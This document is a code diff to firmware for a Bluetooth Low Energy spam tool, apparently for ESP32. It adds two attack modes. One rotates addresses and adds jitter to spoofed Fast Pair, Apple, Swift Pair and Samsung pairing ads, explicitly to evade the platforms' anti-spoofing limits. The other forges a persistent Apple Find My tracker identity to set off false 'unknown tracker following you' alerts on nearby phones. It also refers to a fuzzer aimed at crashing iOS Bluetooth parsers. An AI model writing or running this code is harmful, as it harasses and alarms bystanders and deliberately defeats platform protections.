@@ -446,6 +446,37 @@ static int mkSamsung(uint8_t* p) {
     return 15;
 }
 
+// ── Apple Find My offline-finding (unknown-tracker alert) ────────────────────
+// Stable advertised key for the whole session = looks like ONE separated tracker that keeps
+// showing up near the target → trips DULT / "unknown tracker" (Android) + "Found Moving With
+// You" (iOS). OpenHaystack wire format; the BLE MAC is derived from the key (top 2 bits forced).
+static uint8_t s_fmKey[28];
+static uint8_t s_fmAddr[6];
+static void trackerInit() {
+    for (int i = 0; i < 28; i++) s_fmKey[i] = rnd8();
+    s_fmKey[0] |= 0xC0;                       // random-static top bits (also used in the MAC)
+    // NimBLE addr is little-endian: addr[5] = key[0] (MSB over the air) ... addr[0] = key[5].
+    s_fmAddr[5] = s_fmKey[0];
+    s_fmAddr[4] = s_fmKey[1];
+    s_fmAddr[3] = s_fmKey[2];
+    s_fmAddr[2] = s_fmKey[3];
+    s_fmAddr[1] = s_fmKey[4];
+    s_fmAddr[0] = s_fmKey[5];
+}
+static int mkFindMy(uint8_t* p) {
+    int i = 0;
+    p[i++] = 0x1E;                 // AD length (30 bytes follow)
+    p[i++] = 0xFF;                 // manufacturer-specific data
+    p[i++] = 0x4C; p[i++] = 0x00;  // Apple company id 0x004C
+    p[i++] = 0x12;                 // Find My offline-finding type
+    p[i++] = 0x19;                 // offline-finding payload length (25)
+    p[i++] = 0x00;                 // status byte
+    memcpy(p + i, s_fmKey + 6, 22); i += 22;  // advertised key bytes 6..27
+    p[i++] = (uint8_t)(s_fmKey[0] >> 6);      // key bits 0..1
+    p[i++] = 0x00;                 // hint
+    return i;                      // 31 bytes total
+}
+
 // ── crash-hunt fuzzer (malformed Apple Continuity) ───────────────────────────
 // Targets the iOS parser-bug class the old crash lived in. Strategy via `strat`:
 //  0 length-mismatch · 1 nearby-action-mutate · 2 stacked-inconsistent · 3 oversize/truncate · 4 cycle
@@ -633,6 +664,56 @@ void BleSpamModule::task(void*) {
             continue;
         }
 
+        // KITCHEN STEALTH (0x0D): rolling Fast Pair cast = SUSTAINED Android backbone (same proven
+        // 0x09 scheduler: one fixed-address genuine model on air per jittered dwell, retire+refresh
+        // so it never trips the clamp or dead-ends on cooldown). On alternate ticks air ONE churned
+        // Apple-action / Swift Pair / Samsung ad on a fresh NRPA — those have no anti-spoof clamp, so
+        // churn is fine and iOS + Windows + Samsung get hit while Android keeps landing. This is the
+        // fix for 0x06's decay (its Fast Pair component churned and self-blocked).
+        if (s_attack == ATTACK_KITCHEN_STEALTH) {
+            if (s_rollStage == 0) { vTaskDelay(pdMS_TO_TICKS(50)); continue; }
+            if ((int32_t)(millis() - nextSwitch) >= 0) {       // dwell boundary → advance rolling cast
+                curIdx = (uint8_t)((curIdx + 1) % s_rollStage);
+                RollSlot& ns = s_roll[curIdx];
+                if (ns.showsLeft == 0) {
+                    s_rollLastSeen[ns.poolIdx] = millis();
+                    uint16_t nx = rollPickFresh();
+                    ns.poolIdx = nx; s_rollLastSeen[nx] = millis();
+                    for (int b = 0; b < 6; b++) ns.addr[b] = rnd8();
+                    ns.addr[5] |= 0xC0; ns.showsLeft = ROLL_SHOWS;
+                } else {
+                    ns.showsLeft--;
+                }
+                uint32_t base = s_dwellMs ? s_dwellMs : 4000;
+                uint32_t jit  = base / 2 + (esp_random() % base);
+                nextSwitch = millis() + jit;
+            }
+            static uint8_t ksx = 0;
+            ksx++;
+            ble_gap_adv_stop();
+            int len;
+            if (ksx & 1) {                                     // Android backbone: stealth FP identity
+                RollSlot& d = s_roll[curIdx];
+                len = mkFastpairModel(buf, s_rollPool[d.poolIdx]);
+                ble_hs_id_set_rnd(d.addr);                     // FIXED address held across its dwell
+            } else {                                           // interleave a no-clamp protocol on fresh NRPA
+                rotateMac();
+                switch ((ksx >> 1) % 3) {
+                case 0:  len = mkAppleActionCode(buf, APPLE_ACTIONS[ksx % COUNTOF(APPLE_ACTIONS)]); break;
+                case 1:  len = mkSwiftpair(buf); break;
+                default: len = mkSamsung(buf); break;
+                }
+            }
+            if (len > 0 && ble_gap_adv_set_data(buf, len) == 0 &&
+                ble_gap_adv_start(BLE_OWN_ADDR_RANDOM, NULL, BLE_HS_FOREVER, &pr, NULL, NULL) == 0) {
+                s_packets++;
+            }
+            n++;
+            uint8_t jiv = (uint8_t)(iv - iv / 4 + (esp_random() % (iv / 2 + 1)));  // ±25% cadence
+            vTaskDelay(pdMS_TO_TICKS(jiv < 5 ? 5 : jiv));
+            continue;
+        }
+
         // APPLE FIXED-CAST (0x0C): aired like the Fast Pair rolling path, but each slot airs an
         // Apple nearby-action with its OWN fixed address held across the dwell — a few persistent
         // "devices" instead of a new MAC every ad. On a dwell boundary we rotate slots; a spent
@@ -666,6 +747,23 @@ void BleSpamModule::task(void*) {
             n++;
             uint8_t jiv = (uint8_t)(iv - iv / 4 + (esp_random() % (iv / 2 + 1)));  // ±25% cadence
             vTaskDelay(pdMS_TO_TICKS(jiv < 5 ? 5 : jiv));
+            continue;
+        }
+
+        // UNKNOWN-TRACKER ALERT (0x0E): one stable Find My offline-finding identity, fixed key +
+        // fixed derived MAC held for the whole session → a single separated tracker persistently
+        // near the target. No churn (a churning tracker wouldn't read as "the same one following").
+        if (s_attack == ATTACK_TRACKER) {
+            int len = mkFindMy(buf);
+            ble_gap_adv_stop();
+            ble_hs_id_set_rnd(s_fmAddr);                        // key-derived fixed MAC
+            if (ble_gap_adv_set_data(buf, len) == 0 &&
+                ble_gap_adv_start(BLE_OWN_ADDR_RANDOM, NULL, BLE_HS_FOREVER, &pr, NULL, NULL) == 0) {
+                s_packets++;
+            }
+            n++;
+            uint16_t tiv = s_intervalMs < 5 ? 5 : s_intervalMs;  // ~AirTag cadence if left at default
+            vTaskDelay(pdMS_TO_TICKS(tiv));
             continue;
         }
 
@@ -703,7 +801,7 @@ void BleSpamModule::task(void*) {
 
 // ── lifecycle / getters ──────────────────────────────────────────────────────
 bool BleSpamModule::start(uint8_t attack) {
-    if (attack < ATTACK_APPLE || attack > ATTACK_APPLE_FIXED) return false;
+    if (attack < ATTACK_APPLE || attack > ATTACK_TRACKER) return false;
     if (s_running) stop();
     if (SpamModule::isRunning()) SpamModule::stop();   // one BLE broadcaster on the shared radio
     if (attack == ATTACK_FASTPAIR_REAL)                                   // earbud fixed cast
@@ -720,6 +818,12 @@ bool BleSpamModule::start(uint8_t attack) {
     }
     if (attack == ATTACK_APPLE_FIXED)                                    // Apple stable-MAC fixed cast
         appleFixedInit(s_macHold);                                       // macHold = cast size (<=8)
+    if (attack == ATTACK_KITCHEN_STEALTH) {                              // great kitchen sink: FP roll backbone
+        s_rollPool = ROLL_POOL; s_rollPoolN = (uint16_t)COUNTOF(ROLL_POOL);
+        rollInit(s_macHold ? s_macHold : 3);                            // <=4 cast stays clamp-safe
+    }
+    if (attack == ATTACK_TRACKER)                                        // one stable Find My tracker identity
+        trackerInit();
     if (attack == ATTACK_FUZZ) {
         s_fuzzSeed = esp_random(); if (s_fuzzSeed == 0) s_fuzzSeed = 1;  // new coverage each run
         s_fuzzState = s_fuzzSeed; s_fuzzIdx = 0;                         // seed echoed per packet for replay
